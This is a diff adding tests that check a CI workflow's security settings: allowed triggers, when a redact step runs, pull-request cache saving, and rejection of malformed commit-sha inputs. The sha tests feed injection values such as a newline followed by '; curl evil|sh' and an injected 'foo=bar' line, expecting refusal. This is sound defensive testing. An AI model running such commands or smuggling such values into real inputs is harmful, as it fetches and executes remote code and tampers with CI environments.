@@ -82,6 +82,11 @@ test("seed-real is a job with a timeout and a pinned runner, and takes no extra 
   assert.doesNotMatch(WORKFLOW, /\n\s+needs: .*seed-real/, "no job waits for seed-real");
 });
 
+test("the workflow runs only on pull_request, push to master and workflow_dispatch (no pull_request_target, no workflow_run)", () => {
+  assert.doesNotMatch(WORKFLOW, /pull_request_target|workflow_run/);
+  assert.match(WORKFLOW, /^on:\n {2}pull_request:\n {2}push:\n {4}branches: \[master\]\n {2}workflow_dispatch:\n/m);
+});
+
 test("every action the seed-real job and the image action use is pinned to a full commit sha", () => {
   const uses = [...JOB.matchAll(/^\s*(?:- )?uses: (\S+)/gm), ...ACTION.matchAll(/^\s*(?:- )?uses: (\S+)/gm)].map((m) => m[1]);
   assert.ok(uses.length >= 6, "the job and the action use several actions");
@@ -134,6 +139,12 @@ test("only redacted report files are uploaded, and only after redact and scan su
   }
 });
 
+test("the redact step runs only when the job failed", () => {
+  const redactStep = stepsOf(JOB).find((s) => /id: redact/.test(s));
+  assert.ok(redactStep);
+  assert.match(redactStep, /\n\s+if: failure\(\)\n/);
+});
+
 test("a successful run asserts that the raw test output holds no password", () => {
   const step = stepsOf(JOB).find((s) => /accounts-file\.js scan /.test(s) && /if: success\(\)/.test(s));
   assert.ok(step, "a scan step on success");
@@ -149,6 +160,48 @@ test("the image cache key is exact: sha, compose file, OS and architecture, no r
     assert.ok(keys[0].includes(part), `the key has ${part}`);
   }
   assert.match(ACTION, /\[0-9a-f\]\{40\}/, "the sha is checked to be 40 lowercase hex characters");
+});
+
+test("the cache is saved only by runs that are not pull requests (a pull request restores, never saves)", () => {
+  const steps = stepsOf(ACTION.slice(ACTION.indexOf("steps:")));
+  const save = steps.find((s) => /actions\/cache\/save@/.test(s));
+  assert.ok(save, "a save step");
+  assert.match(save, /if: steps\.restore\.outputs\.cache-hit != 'true' && github\.event_name != 'pull_request'/);
+});
+
+// the resolve step's script, run on its own with the values a caller could pass
+function runResolve(coreRef) {
+  const { spawnSync } = require("node:child_process");
+  const os = require("node:os");
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "resolve-"));
+  fs.mkdirSync(path.join(dir, "ops", "ci"), { recursive: true });
+  fs.mkdirSync(path.join(dir, "ops", "preview"), { recursive: true });
+  fs.writeFileSync(path.join(dir, "ops", "ci", "core-ref"), "7b3bcb3050c0c8f4e2fad0df2e2176ce65c2aacf\n");
+  fs.copyFileSync(path.join(ROOT, "ops", "preview", "compose.preview.yml"), path.join(dir, "ops", "preview", "compose.preview.yml"));
+  const files = { out: path.join(dir, "output"), env: path.join(dir, "env"), summary: path.join(dir, "summary") };
+  for (const f of Object.values(files)) fs.writeFileSync(f, "");
+  const script = runScripts(ACTION)[0];
+  const r = spawnSync("bash", ["-c", script], {
+    cwd: dir,
+    encoding: "utf8",
+    env: { PATH: process.env.PATH, INPUT_CORE_REF: coreRef, GITHUB_OUTPUT: files.out, GITHUB_ENV: files.env, GITHUB_STEP_SUMMARY: files.summary, RUNNER_TEMP: dir },
+  });
+  return { code: r.status, out: fs.readFileSync(files.out, "utf8"), env: fs.readFileSync(files.env, "utf8"), core: fs.readFileSync(path.join(dir, "ops", "ci", "core-ref"), "utf8") };
+}
+
+test("the sha input is one line of 40 lowercase hex characters: a value with a second line is refused and writes nothing", () => {
+  const sha = "0123456789abcdef0123456789abcdef01234567";
+  const ok = runResolve(sha);
+  assert.equal(ok.code, 0);
+  assert.match(ok.out, new RegExp(`^sha=${sha}\\n`, "m"));
+  assert.equal(runResolve("").code, 0, "empty: the committed pin");
+  for (const bad of [`${sha}\nfoo=bar`, `x\n${sha}`, `${sha}\n; curl evil|sh`, `${sha.toUpperCase()}`, sha.slice(1), `${sha} `, `${sha}\n`]) {
+    const r = runResolve(bad);
+    assert.notEqual(r.code, 0, `accepted ${JSON.stringify(bad)}`);
+    assert.equal(r.out, "", `${JSON.stringify(bad)}: nothing reached GITHUB_OUTPUT`);
+    assert.equal(r.env, "", `${JSON.stringify(bad)}: nothing reached GITHUB_ENV`);
+    assert.doesNotMatch(r.core, /foo=bar|curl/, "the pin file is not written");
+  }
 });
 
 test("the backend label is compared after both the load and the build, unconditionally", () => {
